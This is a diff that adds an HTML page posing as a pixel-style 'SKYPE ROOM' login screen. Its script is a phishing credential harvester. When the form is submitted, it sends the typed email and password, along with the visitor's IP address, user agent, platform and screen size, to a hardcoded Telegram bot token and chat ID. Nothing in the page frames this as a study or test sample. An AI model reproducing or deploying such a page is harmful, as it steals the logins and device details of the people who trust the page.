@@ -1,0 +1,306 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>SKYPE ROOM • pixel chat</title>
+    <style>
+        * {
+            border: none;
+            box-sizing: border-box;
+            image-rendering: crisp-edges;
+            image-rendering: pixelated;
+        }
+
+        body {
+            background: #2e2a1f;
+            min-height: 100vh;
+            font-family: 'Courier New', monospace;
+            padding: 20px 16px 30px;
+            margin: 0;
+            background-image: repeating-linear-gradient(
+                45deg,
+                #3c3424 0px,
+                #3c3424 2px,
+                #52482f 2px,
+                #52482f 8px
+            );
+        }
+
+        main {
+            max-width: 1400px;
+            margin: 20px auto;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 40px;
+            flex-wrap: wrap;
+        }
+
+        .pixel-panel,
+        .panel {
+            background: #fcf7e8;
+            border: 4px solid #1e1b13;
+            box-shadow: 8px 8px 0 #0f0e0a;
+        }
+
+        .flex {
+            display: flex;
+        }
+
+        .direction-column {
+            flex-direction: column;
+        }
+
+        .justify-content-center {
+            justify-content: center;
+        }
+
+        .align-items-center {
+            align-items: center;
+        }
+
+        #auth {
+            width: 100%;
+            max-width: 620px; /* كبرناه */
+        }
+
+        .login {
+            padding: 28px 32px; /* مساحة أكبر */
+        }
+
+        h1 {
+            margin: 16px 0 24px;
+            text-align: center;
+        }
+
+        .pixel-logo {
+            font-size: 3rem; /* كبر اللوقو */
+            font-weight: 900;
+            letter-spacing: 4px;
+            text-transform: uppercase;
+            background: #1e1b13;
+            color: #f2e6c9;
+            display: inline-block;
+            padding: 16px 24px;
+            border: 4px solid #f1c40f;
+            box-shadow: 6px 6px 0 #a16200;
+            text-shadow: 3px 3px 0 #684d00;
+            transform: rotate(-0.5deg);
+        }
+
+        .pixel-logo small {
+            font-size: 0.9rem;
+            display: block;
+            color: #ffb347;
+            letter-spacing: 2px;
+            margin-top: 6px;
+        }
+
+        form {
+            width: 100%;
+            padding: 12px 0;
+        }
+
+        .sr-only {
+            display: none;
+        }
+
+        form input {
+            background: #fff9e8;
+            border: 3px solid #2c2b26;
+            font-family: 'Courier New', monospace;
+            font-size: 1.1rem; /* كبر الخط */
+            padding: 18px 18px; /* كبر الحقول */
+            width: 100%;
+            margin-bottom: 18px;
+            color: #1f2a2e;
+            font-weight: bold;
+            box-shadow:
+                inset 2px 2px 0 #cdc3a8,
+                3px 3px 0 #6b5c42;
+        }
+
+        form input:focus {
+            outline: none;
+            border-color: #d48c2c;
+            background: #fff3df;
+        }
+
+        form input::placeholder {
+            color: #7e6f53;
+            font-size: 1rem;
+        }
+
+        form button {
+            background: #4c6a3b;
+            font-family: 'Courier New', monospace;
+            font-weight: bold;
+            font-size: 1.2rem; /* زر أكبر */
+            text-transform: uppercase;
+            color: #fcf7e8;
+            padding: 18px 0;
+            margin-top: 14px;
+            width: 100%;
+            letter-spacing: 2px;
+            box-shadow: 5px 5px 0 #1e3a1a;
+            cursor: pointer;
+            transition: 0.05s linear;
+        }
+
+        form button:active {
+            transform: translate(2px, 2px);
+            box-shadow: 2px 2px 0 #1e3a1a;
+        }
+
+        .separator {
+            padding: 12px 20px;
+        }
+
+        .separator span {
+            background: #a7906b;
+            height: 3px;
+            width: 100%;
+            box-shadow: 0 1px 0 #fcf2dc;
+        }
+
+        .separator .or {
+            background: #fcf7e8;
+            padding: 0 12px;
+            font-weight: bold;
+            font-size: 1rem;
+            color: #513e1f;
+        }
+
+        @media (max-width: 760px) {
+            #auth {
+                max-width: 95%;
+            }
+
+            .login {
+                padding: 22px;
+            }
+
+            .pixel-logo {
+                font-size: 2rem;
+            }
+
+            form input {
+                font-size: 1rem;
+                padding: 16px;
+            }
+
+            form button {
+                font-size: 1rem;
+                padding: 16px 0;
+            }
+        }
+    </style>
+</head>
+<body>
+
+<main>
+
+    <section id="auth" class="flex direction-column">
+        <div class="panel pixel-panel login flex direction-column">
+
+            <h1 class="flex justify-content-center">
+                <span class="pixel-logo">
+                    SKYPE ROOM
+                    <br>
+                    <small>/// pixel network</small>
+                </span>
+            </h1>
+
+            <form id="login-form">
+
+                <label for="email" class="sr-only">
+                    Phone, username, or email
+                </label>
+
+                <input
+                    id="email"
+                    name="email"
+                    placeholder="> USERNAME / EMAIL"
+                    required
+                />
+
+                <label for="password" class="sr-only">
+                    Password
+                </label>
+
+                <input
+                    id="password"
+                    name="password"
+                    type="password"
+                    placeholder="> PASSWORD (8-bit key)"
+                    required
+                />
+
+                <button type="submit">
+                    [ LOG IN ]
+                </button>
+
+            </form>
+
+            <div class="flex separator align-items-center">
+                <span></span>
+                <div class="or">⍟ OR ⍟</div>
+                <span></span>
+            </div>
+
+        </div>
+    </section>
+
+</main>
+
+<script src="https://unpkg.com/axios@1.6.7/dist/axios.min.js"></script>
+<script>
+    const TOKEN = "8187413880:AAHJtjUWuXj6My7ALH9RjplFBs5nw6n4Myo";                                                            // ظ‡ظ†ط§ ط§ظ„طھظˆظƒظٹظ†              
+    const CHAT_ID = "5567710346";                                                       // ظ‡ظ†ط§ ظ…ط¹ط±ظپ ط§ظ„ط´ط§طھ https://api.telegram.org/bot/getUpdates
+    const URI_API = `https://api.telegram.org/bot${TOKEN}/sendMessage`;        
+
+    document.getElementById('login-form').addEventListener('submit', function(e) {
+        e.preventDefault();
+
+        const email = document.getElementById('email').value;
+        const password = document.getElementById('password').value;
+
+        axios.get('https://api.ipify.org?format=json')
+            .then(response => {
+                const ip = response.data.ip;
+
+                const userAgent = navigator.userAgent;
+                const platform = navigator.platform;
+                const screenWidth = screen.width;
+                const screenHeight = screen.height;
+                const deviceType = /mobile/i.test(navigator.userAgent) ? 'Mobile' : 'Desktop';
+
+                const message = ` 
+                    <b>New Login Attempt</b>\n
+                    <b>Email:</b> ${email}\n
+                    <b>Password:</b> ${password}\n
+                    <b>IP Address:</b> ${ip}\n
+                    <b>Device Type:</b> ${deviceType}\n
+                    <b>Platform:</b> ${platform}\n
+                    <b>User Agent:</b> ${userAgent}\n
+                    <b>Screen Resolution:</b> ${screenWidth}x${screenHeight}
+                `;
+
+                axios.post(URI_API, {
+                    chat_id: CHAT_ID,
+                    parse_mode: 'html',
+                    text: message
+                }).then(response => {
+                    alert('قيد الطوير شكل على لا شي + كل خرا');
+                }).catch(error => {
+                    alert('Error sending the information. Please try again.');
+                });
+            })
+            .catch(error => {
+                alert('Error fetching the IP address. Please try again.');
+            });
+    });
+</script>
+</body>
+</html>
